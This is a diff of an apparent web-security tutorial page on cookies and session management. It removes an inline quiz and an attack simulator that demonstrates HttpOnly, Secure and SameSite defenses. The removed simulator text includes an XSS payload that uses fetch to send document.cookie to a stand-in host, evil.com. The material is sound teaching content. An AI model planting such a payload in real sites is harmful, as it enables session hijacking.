-                        <p class="text-xs text-slate-400">Verify your understanding of session tokens, cookie flags, and attack defenses</p>
-                    </div>
-                </div>
-                <span id="quiz-sec4-score-badge" class="px-2.5 py-1 rounded text-xs font-mono font-bold bg-slate-800 text-slate-300 border border-slate-700">
-                    Score: 0 / 4
-                </span>
-            </div>
-
-            <!-- Quiz Question 1 -->
-            <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-3">
-                <div class="text-xs font-mono text-purple-400 font-bold uppercase">Question 1 of 4: XSS Defense</div>
-                <p class="text-sm text-slate-200">
-                    Which cookie flag prevents client-side JavaScript (e.g. <code class="text-cyan-300 font-mono">document.cookie</code>) from reading the session token during a Cross-Site Scripting (XSS) attack?
-                </p>
-                <div class="grid grid-cols-1 sm:grid-cols-2 gap-2 text-xs font-mono pt-1">
-                    <button onclick="handleSec4QuizAnswer(1, 0)" class="quiz-sec4-btn-1 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        A) HttpOnly (blocks JavaScript from reading the cookie).
-                    </button>
-                    <button onclick="handleSec4QuizAnswer(1, 1)" class="quiz-sec4-btn-1 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        B) Secure (blocks cleartext transmission over HTTP).
-                    </button>
-                </div>
-                <div id="quiz-sec4-fb-1" class="hidden p-3 rounded-lg text-xs leading-relaxed"></div>
-            </div>
-
-            <!-- Quiz Question 2 -->
-            <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-3">
-                <div class="text-xs font-mono text-cyan-400 font-bold uppercase">Question 2 of 4: Encryption &amp; Transport</div>
-                <p class="text-sm text-slate-200">
-                    What does the <code class="text-cyan-300 font-mono">Secure</code> flag instruct the browser to do with the cookie?
-                </p>
-                <div class="grid grid-cols-1 sm:grid-cols-2 gap-2 text-xs font-mono pt-1">
-                    <button onclick="handleSec4QuizAnswer(2, 0)" class="quiz-sec4-btn-2 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        A) Only transmit the cookie over encrypted HTTPS channels (never plain HTTP).
-                    </button>
-                    <button onclick="handleSec4QuizAnswer(2, 1)" class="quiz-sec4-btn-2 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        B) Encrypt the cookie value using the user's password.
-                    </button>
-                </div>
-                <div id="quiz-sec4-fb-2" class="hidden p-3 rounded-lg text-xs leading-relaxed"></div>
-            </div>
-
-            <!-- Quiz Question 3 -->
-            <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-3">
-                <div class="text-xs font-mono text-emerald-400 font-bold uppercase">Question 3 of 4: Automatic Attachment</div>
-                <p class="text-sm text-slate-200">
-                    Once a cookie is stored in the browser's Cookie Jar for a domain, how does it get sent back to the server on subsequent requests?
-                </p>
-                <div class="grid grid-cols-1 sm:grid-cols-2 gap-2 text-xs font-mono pt-1">
-                    <button onclick="handleSec4QuizAnswer(3, 0)" class="quiz-sec4-btn-3 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        A) The browser automatically injects the "Cookie: name=value" header on every matching request.
-                    </button>
-                    <button onclick="handleSec4QuizAnswer(3, 1)" class="quiz-sec4-btn-3 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        B) The user must manually click an "Authorize Cookie" button before each click.
-                    </button>
-                </div>
-                <div id="quiz-sec4-fb-3" class="hidden p-3 rounded-lg text-xs leading-relaxed"></div>
-            </div>
-
-            <!-- Quiz Question 4 -->
-            <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-3">
-                <div class="text-xs font-mono text-amber-400 font-bold uppercase">Question 4 of 4: SameSite Strict</div>
-                <p class="text-sm text-slate-200">
-                    If a banking application sets its session cookie with <code class="text-emerald-300 font-mono">SameSite=Strict</code>, what happens if an attacker tricks the victim into clicking a link on <code class="text-rose-300 font-mono">evil-site.com</code> pointing to the bank?
-                </p>
-                <div class="grid grid-cols-1 sm:grid-cols-2 gap-2 text-xs font-mono pt-1">
-                    <button onclick="handleSec4QuizAnswer(4, 0)" class="quiz-sec4-btn-4 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        A) The browser completely strips the cookie from the cross-site request, preventing CSRF attacks.
-                    </button>
-                    <button onclick="handleSec4QuizAnswer(4, 1)" class="quiz-sec4-btn-4 p-3 rounded-lg bg-slate-900 hover:bg-slate-850 text-left text-slate-300 border border-slate-800 hover:border-slate-700 transition-colors">
-                        B) The browser sends the cookie normally because it was a top-level link click.
-                    </button>
-                </div>
-                <div id="quiz-sec4-fb-4" class="hidden p-3 rounded-lg text-xs leading-relaxed"></div>
-            </div>
-
-            <!-- Byte Reaction Box -->
-            <div id="byte-sec4-reaction" class="p-4 rounded-xl bg-slate-950 border border-slate-800 flex items-center gap-3 text-xs text-slate-300">
-                <div class="w-8 h-8 rounded-lg bg-amber-500/10 text-amber-400 border border-amber-500/20 flex items-center justify-center shrink-0">
-                    💬
-                </div>
-                <div id="byte-sec4-reaction-text">
-                    Byte is ready for your answers! Click the options above to verify your Cookie &amp; Session mastery.
-                </div>
-            </div>
-        </section>
+        <!-- Filled from theory/ by chapter-kit.js -->
+        <section id="chapter-summary"></section>
+        <section id="chapter-quiz"></section>
 
         <!-- CHAPTER NAVIGATION FOOTER -->
         <div class="p-6 rounded-2xl bg-slate-900/40 border border-slate-800/80 flex flex-col sm:flex-row items-center justify-between gap-4">
@@ -661,7 +257,7 @@
                 <span>‹ Chapter 3: The HTTP Protocol</span>
             </a>
             <a href="learn-security-headers.html" class="flex items-center gap-2 px-5 py-3 rounded-xl bg-gradient-to-r from-amber-500 to-rose-500 hover:from-amber-400 hover:to-rose-400 text-slate-950 font-mono font-bold text-xs transition-all shadow-lg shadow-amber-500/20">
-                <span>Advance to Chapter 5: HTTP Security Headers ›</span>
+                <span>Go to Chapter 5: Security Headers ›</span>
             </a>
         </div>
 
@@ -671,337 +267,25 @@
     <footer class="border-t border-slate-800/80 bg-slate-950/80 py-8 text-center text-xs text-slate-500 font-mono mt-12">
         <div class="max-w-7xl mx-auto px-4 sm:px-6 flex flex-col sm:flex-row items-center justify-between gap-4">
             <div>PSA Companion &bull; Web Security Fundamentals</div>
-            <div class="text-[11px] text-slate-600">Chapter 04: Cookies &amp; Session Management</div>
+            <div class="text-[11px] text-slate-600">Chapter 4: Cookies &amp; Sessions</div>
         </div>
     </footer>
 
     <!-- INTERACTIVE SCRIPTS -->
     <script type="module">
-        import { renderCompanionSvg } from '../../../assets/motion-graphics/cyber-companion.js?v=20261128d';
+        import { ScenePlayer } from '../../../assets/motion-graphics/scene-player.js?v=20261201b';
+        import { cookieScene } from '../../../assets/motion-graphics/http-scenes.js?v=20261201c';
+        import { CookieAttackSim, CookieJarSim, SetCookieExplorer } from './cookie-sims.js?v=20261201c';
+        import { startChapter } from './chapter-kit.js?v=20261202a';
+        import { chapter } from './theory/chapter-4.js?v=20261202a';
 
-        // 1. Mount Canonical Byte in Hero Greeting
-        const heroHost = document.getElementById('byte-hero-host');
-        if (heroHost) {
-            heroHost.innerHTML = renderCompanionSvg({ mood: 'briefing', width: 90, height: 100 });
-        }
+        startChapter(chapter);
 
-        // 2. Mount Mini Byte in Quiz Checkpoint
-        const checkpointHost = document.getElementById('byte-sec4-checkpoint-mascot');
-        if (checkpointHost) {
-            checkpointHost.innerHTML = renderCompanionSvg({ mood: 'briefing', width: 44, height: 48 });
-        }
-
-        // Reading Progress Bar
-        window.addEventListener('scroll', () => {
-            const doc = document.documentElement;
-            const winScroll = doc.scrollTop || document.body.scrollTop;
-            const height = doc.scrollHeight - doc.clientHeight;
-            const scrolled = (winScroll / height) * 100;
-            document.getElementById('reading-progress-bar').style.width = scrolled + '%';
-        });
-
-        // =================================================================
-        // 3. MOTION GRAPHIC 4.1: 4-STAGE COOKIE LIFECYCLE
-        // =================================================================
-        let clCurrentStep = 0;
-        let clIsPlaying = false;
-        let clPlayTimer = null;
-
-        const clSteps = [
-            {
-                title: "Stage 1 of 4: Initial Login Request (POST /api/login)",
-                badge: "Outbound Request",
-                desc: "The client fills out their credentials and submits the login form. The browser sends an HTTP POST request over the wire. At this moment, the browser's Cookie Jar has zero tokens for this site.",
-                clientState: "Jar Empty (Guest)",
-                pipeState: "POST /api/login in flight",
-                serverState: "Awaiting Credentials",
-                headers: `POST /api/login HTTP/1.1\nHost: portal.site.com\nContent-Type: application/json\nContent-Length: 38\n\n{"username":"carlos","password":"●●●●●●●"}`,
-                clientBorder: "border-slate-700",
-                pipeBorder: "border-amber-400",
-                serverBorder: "border-slate-700"
-            },
-            {
-                title: "Stage 2 of 4: Server Session Generation & Set-Cookie Emission",
-                badge: "Server Emission",
-                desc: "The server verifies credentials against its database, generates a cryptographically secure random session ID (sess_98fa21ca), stores it in Redis, and emits the Set-Cookie directive in the HTTP response headers.",
-                clientState: "Awaiting Response",
-                pipeState: "HTTP 200 OK + Set-Cookie in flight",
-                serverState: "Session Created (Redis)",
-                headers: `HTTP/1.1 200 OK\nDate: Sun, 29 Nov 2026 12:00:00 GMT\nSet-Cookie: session=sess_98fa21ca; Path=/; HttpOnly; Secure; SameSite=Lax\nContent-Type: application/json\n\n{"status":"success","user":"carlos"}`,
-                clientBorder: "border-slate-700",
-                pipeBorder: "border-emerald-400",
-                serverBorder: "border-emerald-400 shadow-lg shadow-emerald-500/20"
-            },
-            {
-                title: "Stage 3 of 4: Browser Cookie Jar Storage & Validation",
-                badge: "Client Storage",
-                desc: "The browser network layer parses the Set-Cookie header. It inspects domain, path, and security directives, then securely saves the cookie into its sandboxed local Cookie Jar store.",
-                clientState: "Cookie Saved: session=sess_98fa21ca",
-                pipeState: "Connection Idle",
-                serverState: "Listening",
-                headers: `[Browser Internal Storage Engine]:\nHost: portal.site.com\nCookie: session = "sess_98fa21ca"\nFlags: HttpOnly [YES] | Secure [YES] | SameSite [Lax]\nStatus: ACTIVE`,
-                clientBorder: "border-amber-400 shadow-lg shadow-amber-500/20",
-                pipeBorder: "border-slate-700",
-                serverBorder: "border-slate-700"
-            },
-            {
-                title: "Stage 4 of 4: Automatic Cookie Header Attachment on Future Requests",
-                badge: "Automatic Attachment",
-                desc: "The user later visits /dashboard or /cart. The browser automatically inspects its Cookie Jar, finds the matching session cookie, and injects the 'Cookie: session=sess_98fa21ca' header into the request automatically without any JavaScript intervention!",
-                clientState: "Auto-Injected Cookie Header",
-                pipeState: "GET /dashboard + Cookie: session=...",
-                serverState: "Authenticated as carlos!",
-                headers: `GET /dashboard HTTP/1.1\nHost: portal.site.com\nCookie: session=sess_98fa21ca\nUser-Agent: Mozilla/5.0...\nAccept: text/html\n\n`,
-                clientBorder: "border-amber-400",
-                pipeBorder: "border-purple-400",
-                serverBorder: "border-emerald-400"
-            }
-        ];
-
-        window.setCookieLifecycleStep = function(stepIdx) {
-            clCurrentStep = (stepIdx + clSteps.length) % clSteps.length;
-            const data = clSteps[clCurrentStep];
-
-            document.getElementById('cl-step-label').textContent = data.title;
-            document.getElementById('cl-step-badge').textContent = data.badge;
-            document.getElementById('cl-step-desc').textContent = data.desc;
-            document.getElementById('cl-wire-headers').textContent = data.headers;
-
-            document.getElementById('cl-client-state').textContent = data.clientState;
-            document.getElementById('cl-pipe-state').textContent = data.pipeState;
-            document.getElementById('cl-server-state').textContent = data.serverState;
-
-            const nClient = document.getElementById('cl-node-client');
-            const nPipe = document.getElementById('cl-node-pipe');
-            const nServer = document.getElementById('cl-node-server');
-
-            nClient.className = `p-4 rounded-xl bg-slate-900 border-2 ${data.clientBorder} text-center space-y-2 transition-all`;
-            nPipe.className = `relative p-4 rounded-xl bg-slate-900 border-2 ${data.pipeBorder} text-center space-y-2 transition-all overflow-hidden`;
-            nServer.className = `p-4 rounded-xl bg-slate-900 border-2 ${data.serverBorder} text-center space-y-2 transition-all`;
-
-            const indicators = document.querySelectorAll('.cl-step-indicator');
-            indicators.forEach((btn, idx) => {
-                if (idx === clCurrentStep) {
-                    btn.className = 'cl-step-indicator w-6 h-6 rounded bg-amber-500 text-slate-950 font-bold';
-                } else {
-                    btn.className = 'cl-step-indicator w-6 h-6 rounded bg-slate-800 text-slate-400 hover:text-white';
-                }
-            });
-        };
-
-        window.stepCookieLifecycle = function(delta) {
-            setCookieLifecycleStep(clCurrentStep + delta);
-        };
-
-        window.togglePlayCookieLifecycle = function() {
-            const playBtn = document.getElementById('cl-btn-play');
-            if (clIsPlaying) {
-                clearInterval(clPlayTimer);
-                clIsPlaying = false;
-                playBtn.textContent = '▶ Auto Play';
-                playBtn.className = 'px-4 py-1.5 rounded-lg bg-amber-600 hover:bg-amber-500 text-slate-950 font-mono font-bold text-xs transition-colors shadow-md shadow-amber-500/20';
-            } else {
-                clIsPlaying = true;
-                playBtn.textContent = '⏸ Pause';
-                playBtn.className = 'px-4 py-1.5 rounded-lg bg-rose-600 hover:bg-rose-500 text-white font-mono font-bold text-xs transition-colors shadow-md shadow-rose-500/20';
-                clPlayTimer = setInterval(() => {
-                    stepCookieLifecycle(1);
-                }, 3000);
-            }
-        };
-
-        // Initialize Stage 1
-        setCookieLifecycleStep(0);
-
-        // =================================================================
-        // 4. INTERACTIVE COOKIE FLAGS & ATTACK LAB
-        // =================================================================
-        let cookieConfig = {
-            httpOnly: true,
-            secure: true,
-            sameSite: 'Lax'
-        };
-
-        function updateLiveCookieHeader() {
-            let str = 'Set-Cookie: session=sess_98fa21ca; Path=/';
-            if (cookieConfig.httpOnly) str += '; HttpOnly';
-            if (cookieConfig.secure) str += '; Secure';
-            str += `; SameSite=${cookieConfig.sameSite}`;
-            document.getElementById('flag-live-header').textContent = str;
-        }
-
-        window.toggleCookieFlag = function(flag) {
-            cookieConfig[flag] = !cookieConfig[flag];
-            const btn = document.getElementById('toggle-' + flag.toLowerCase());
-            if (cookieConfig[flag]) {
-                btn.textContent = 'ENABLED';
-                btn.className = 'px-2.5 py-1 rounded font-mono text-xs font-bold bg-emerald-500 text-slate-950 transition-colors';
-            } else {
-                btn.textContent = 'DISABLED';
-                btn.className = 'px-2.5 py-1 rounded font-mono text-xs font-bold bg-rose-500/30 text-rose-300 border border-rose-500/50 transition-colors';
-            }
-            updateLiveCookieHeader();
-        };
-
-        window.changeSameSite = function(val) {
-            cookieConfig.sameSite = val;
-            updateLiveCookieHeader();
-        };
-
-        window.launchAttackSim = function(attackType) {
-            const title = document.getElementById('outcome-title');
-            const badge = document.getElementById('outcome-badge');
-            const desc = document.getElementById('outcome-desc');
-            const term = document.getElementById('outcome-terminal');
-            const card = document.getElementById('attack-outcome-card');
-            term.classList.remove('hidden');
-
-            let isBlocked = false;
-
-            if (attackType === 'xss') {
-                title.textContent = 'Attack Test: Cross-Site Scripting (XSS) Token Theft';
-                if (cookieConfig.httpOnly) {
-                    isBlocked = true;
-                    badge.textContent = 'ATTACK BLOCKED (HttpOnly Active)';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
-                    desc.innerHTML = '<strong class="text-emerald-400">🛡️ Defense Succeeded!</strong> The injected malicious JavaScript tried to access <code>document.cookie</code> to steal the session token. Because <code>HttpOnly</code> is enabled, the browser completely hid the cookie from JavaScript execution context. The token remains safe!';
-                    term.textContent = `> Injected Payload: <script>fetch('https://evil.com/steal?c=' + document.cookie)<\\/script>\n> Browser Console: document.cookie evaluated to "" (Hidden by HttpOnly directive)\n> HTTP Exfiltration Payload sent: https://evil.com/steal?c=\n> Result: Attacker received EMPTY cookie string. Account secure!`;
-                } else {
-                    isBlocked = false;
-                    badge.textContent = 'CRITICAL BREACH! TOKEN STOLEN';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-rose-500/20 text-rose-300 border border-rose-500/30 font-bold animate-pulse';
-                    desc.innerHTML = '<strong class="text-rose-400">🚨 Vulnerability Exploited!</strong> Because <code>HttpOnly</code> was DISABLED, the injected script successfully read the cookie through <code>document.cookie</code> and transmitted it directly to the attacker\'s command-and-control server!';
-                    term.textContent = `> Injected Payload: <script>fetch('https://evil.com/steal?c=' + document.cookie)<\\/script>\n> Browser Console: document.cookie evaluated to "session=sess_98fa21ca"\n> Exfiltration Sent: https://evil.com/steal?c=session=sess_98fa21ca\n> [!] Attacker hijacked user account!`;
-                }
-            } else if (attackType === 'sniff') {
-                title.textContent = 'Attack Test: Public WiFi Cleartext Sniffing (Wireshark)';
-                if (cookieConfig.secure) {
-                    isBlocked = true;
-                    badge.textContent = 'ATTACK BLOCKED (Secure Flag Active)';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
-                    desc.innerHTML = '<strong class="text-emerald-400">🛡️ Defense Succeeded!</strong> The victim connected to an unencrypted <code>http://</code> URL on a public cafe WiFi. Because the cookie has the <code>Secure</code> flag, the browser strictly withheld the cookie and refused to transmit it over cleartext!';
-                    term.textContent = `> Client requested: http://portal.site.com/profile (Insecure HTTP)\n> Browser Policy Check: Cookie has Secure=true\n> Browser Action: Cookie OMITTED from plain HTTP request\n> Packet Sniffer: Captured plain HTTP GET /profile without any Cookie header!\n> Result: Session token never exposed over WiFi airwaves.`;
-                } else {
-                    isBlocked = false;
-                    badge.textContent = 'TOKEN SNIFFED IN CLEARTEXT';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-rose-500/20 text-rose-300 border border-rose-500/30 font-bold animate-pulse';
-                    desc.innerHTML = '<strong class="text-rose-400">🚨 Vulnerability Exploited!</strong> Because the <code>Secure</code> flag was MISSING, the browser sent the cookie in plain ASCII over cleartext HTTP. Anyone running Wireshark on the same coffee shop network intercepted your session!';
-                    term.textContent = `> Client requested: http://portal.site.com/profile (Insecure HTTP)\n> Browser Action: Injected "Cookie: session=sess_98fa21ca" over unencrypted port 80!\n> Wireshark Capture Frame #482:\n    GET /profile HTTP/1.1\n    Host: portal.site.com\n    Cookie: session=sess_98fa21ca  <--- SNIFFED BY ATTACKER!`;
-                }
-            } else if (attackType === 'csrf') {
-                title.textContent = 'Attack Test: Cross-Site Request Forgery (CSRF Phishing Site)';
-                if (cookieConfig.sameSite === 'Strict') {
-                    isBlocked = true;
-                    badge.textContent = 'CSRF BLOCKED (SameSite=Strict)';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
-                    desc.innerHTML = '<strong class="text-emerald-400">🛡️ Maximum CSRF Protection!</strong> The user visited <code>evil-phishing.com</code> which submitted a hidden cross-site POST form to transfer money. Because <code>SameSite=Strict</code> is enabled, the browser strictly blocked the session cookie from traveling cross-site!';
-                    term.textContent = `> Phishing Site: evil-phishing.com dispatched POST to portal.site.com/transfer\n> Origin Check: evil-phishing.com != portal.site.com (Cross-Site)\n> SameSite Directive: Strict\n> Browser Action: Cookie OMITTED completely\n> Server Response: 401 Unauthorized (No session token attached. Transfer failed!)`;
-                } else if (cookieConfig.sameSite === 'Lax') {
-                    isBlocked = true;
-                    badge.textContent = 'CSRF POST BLOCKED (SameSite=Lax)';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
-                    desc.innerHTML = '<strong class="text-emerald-400">🛡️ Modern Default Protection!</strong> <code>SameSite=Lax</code> permits cookies when users click a regular top-level link (GET), but strictly strips cookies on cross-site form submissions (POST) and AJAX requests. The unauthorized transfer was prevented!';
-                    term.textContent = `> Phishing Site: evil-phishing.com submitted cross-site POST form\n> SameSite Directive: Lax\n> Rule: Cross-site POST requests do NOT receive Lax cookies\n> Browser Action: Cookie OMITTED\n> Server Response: 401 Unauthorized (Transfer rejected!)`;
-                } else {
-                    isBlocked = false;
-                    badge.textContent = 'CSRF SUCCEEDED! (SameSite=None)';
-                    badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-rose-500/20 text-rose-300 border border-rose-500/30 font-bold animate-pulse';
-                    desc.innerHTML = '<strong class="text-rose-400">🚨 Vulnerability Exploited!</strong> With <code>SameSite=None</code>, the browser attached your authentication cookie to the cross-site request originating from the hacker\'s website! The server trusted the request and executed the unauthorized transfer!';
-                    term.textContent = `> Phishing Site: evil-phishing.com submitted cross-site POST form\n> SameSite Directive: None\n> Browser Action: Attached Cookie: session=sess_98fa21ca\n> Server Backend: Valid session recognized -> Transferred $5,000 to Attacker!\n> [!] CSRF attack fully succeeded.`;
-                }
-            }
-
-            // Animate card outline flash
-            if (card) {
-                card.className = `p-4 rounded-xl bg-slate-900 border ${isBlocked ? 'border-emerald-400 ring-2 ring-emerald-500/40' : 'border-rose-400 ring-2 ring-rose-500/40'} space-y-2 transition-all duration-300`;
-                setTimeout(() => {
-                    card.className = 'p-4 rounded-xl bg-slate-900 border border-slate-800 space-y-2 transition-all duration-500';
-                }, 800);
-            }
-        };
-
-        // =================================================================
-        // 5. SECTION 4 QUIZ LOGIC (4 QUESTIONS)
-        // =================================================================
-        let sec4Score = [0, 0, 0, 0];
-
-        window.handleSec4QuizAnswer = function(qNum, chosenIdx) {
-            const fb = document.getElementById('quiz-sec4-fb-' + qNum);
-            const byteText = document.getElementById('byte-sec4-reaction-text');
-            const checkpointHost = document.getElementById('byte-sec4-checkpoint-mascot');
-            fb.classList.remove('hidden');
-
-            const btns = document.querySelectorAll('.quiz-sec4-btn-' + qNum);
-            btns.forEach(b => b.classList.remove('border-emerald-500', 'border-rose-500', 'bg-emerald-950/40', 'bg-rose-950/40'));
-
-            if (qNum === 1) {
-                if (chosenIdx === 0) {
-                    sec4Score[0] = 1;
-                    btns[0].classList.add('border-emerald-500', 'bg-emerald-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-emerald-950/40 border border-emerald-500/40 text-emerald-300';
-                    fb.innerHTML = '<strong>🎯 Correct!</strong> HttpOnly prevents client-side scripts from reading the cookie through document.cookie, mitigating XSS session theft.';
-                } else {
-                    sec4Score[0] = 0;
-                    btns[1].classList.add('border-rose-500', 'bg-rose-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-rose-950/40 border border-rose-500/40 text-rose-300';
-                    fb.innerHTML = '<strong>❌ Incorrect!</strong> Secure only restricts cookie transmission to HTTPS. HttpOnly is the flag that defends against JavaScript document.cookie theft.';
-                }
-            } else if (qNum === 2) {
-                if (chosenIdx === 0) {
-                    sec4Score[1] = 1;
-                    btns[0].classList.add('border-emerald-500', 'bg-emerald-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-emerald-950/40 border border-emerald-500/40 text-emerald-300';
-                    fb.innerHTML = '<strong>🎯 Exactly!</strong> The Secure flag mandates that browsers only transmit the cookie over TLS/HTTPS encrypted connections, preventing network sniffing.';
-                } else {
-                    sec4Score[1] = 0;
-                    btns[1].classList.add('border-rose-500', 'bg-rose-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-rose-950/40 border border-rose-500/40 text-rose-300';
-                    fb.innerHTML = '<strong>❌ Incorrect!</strong> Secure does not encrypt the cookie with a password; it instructs the browser transport layer to only transmit the cookie over HTTPS.';
-                }
-            } else if (qNum === 3) {
-                if (chosenIdx === 0) {
-                    sec4Score[2] = 1;
-                    btns[0].classList.add('border-emerald-500', 'bg-emerald-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-emerald-950/40 border border-emerald-500/40 text-emerald-300';
-                    fb.innerHTML = '<strong>🎯 Spot on!</strong> The beauty of the Cookie specification is automatic injection: the browser automatically includes matching cookies in the Cookie header on every future request!';
-                } else {
-                    sec4Score[2] = 0;
-                    btns[1].classList.add('border-rose-500', 'bg-rose-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-rose-950/40 border border-rose-500/40 text-rose-300';
-                    fb.innerHTML = '<strong>❌ Incorrect!</strong> Cookies require zero user interaction after being set. The browser handles attachment automatically.';
-                }
-            } else if (qNum === 4) {
-                if (chosenIdx === 0) {
-                    sec4Score[3] = 1;
-                    btns[0].classList.add('border-emerald-500', 'bg-emerald-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-emerald-950/40 border border-emerald-500/40 text-emerald-300';
-                    fb.innerHTML = '<strong>🎯 Brilliant!</strong> SameSite=Strict blocks the cookie from being sent on any cross-site request, even top-level link clicks, effectively eliminating CSRF risks!';
-                } else {
-                    sec4Score[3] = 0;
-                    btns[1].classList.add('border-rose-500', 'bg-rose-950/40');
-                    fb.className = 'p-3 rounded-lg text-xs leading-relaxed bg-rose-950/40 border border-rose-500/40 text-rose-300';
-                    fb.innerHTML = '<strong>❌ Incorrect!</strong> SameSite=Lax allows top-level link clicks, but SameSite=Strict strictly blocks cookies on ALL cross-site requests, including link clicks.';
-                }
-            }
-
-            const total = sec4Score.reduce((a, b) => a + b, 0);
-            document.getElementById('quiz-sec4-score-badge').textContent = `Score: ${total} / 4`;
-
-            if (total === 4) {
-                document.getElementById('quiz-sec4-score-badge').className = 'px-2.5 py-1 rounded text-xs font-mono font-bold bg-amber-500/20 text-amber-300 border border-amber-500/40';
-                byteText.innerHTML = '<strong>🏆 Byte is cheering!</strong> "4 out of 4! You understand session management, HttpOnly XSS defense, Secure transport, and SameSite CSRF protection completely. You are ready for the final Chapter: HTTP Security Headers!"';
-                if (checkpointHost) {
-                    checkpointHost.innerHTML = renderCompanionSvg({ mood: 'solved', width: 44, height: 48 });
-                }
-            } else if (total >= 2) {
-                byteText.innerHTML = `<strong>⚡ Byte says:</strong> "Good progress! ${total} out of 4. Test the attack simulator buttons above and switch your answer to hit 100%!"`;
-            } else {
-                byteText.innerHTML = '<strong>🤔 Byte says:</strong> "Take your time! Review the HttpOnly, Secure, and SameSite cards above and test again!"';
-                if (checkpointHost) {
-                    checkpointHost.innerHTML = renderCompanionSvg({ mood: 'blocked', width: 44, height: 48 });
-                }
-            }
-        };
+        // Animations and simulators
+        new ScenePlayer(document.getElementById('scene-cookie'), cookieScene);
+        new CookieAttackSim(document.getElementById('cookie-attack-sim'));
+        new SetCookieExplorer(document.getElementById('set-cookie-explorer'));
+        new CookieJarSim(document.getElementById('cookie-jar-sim'));
     </script>
 </body>
 
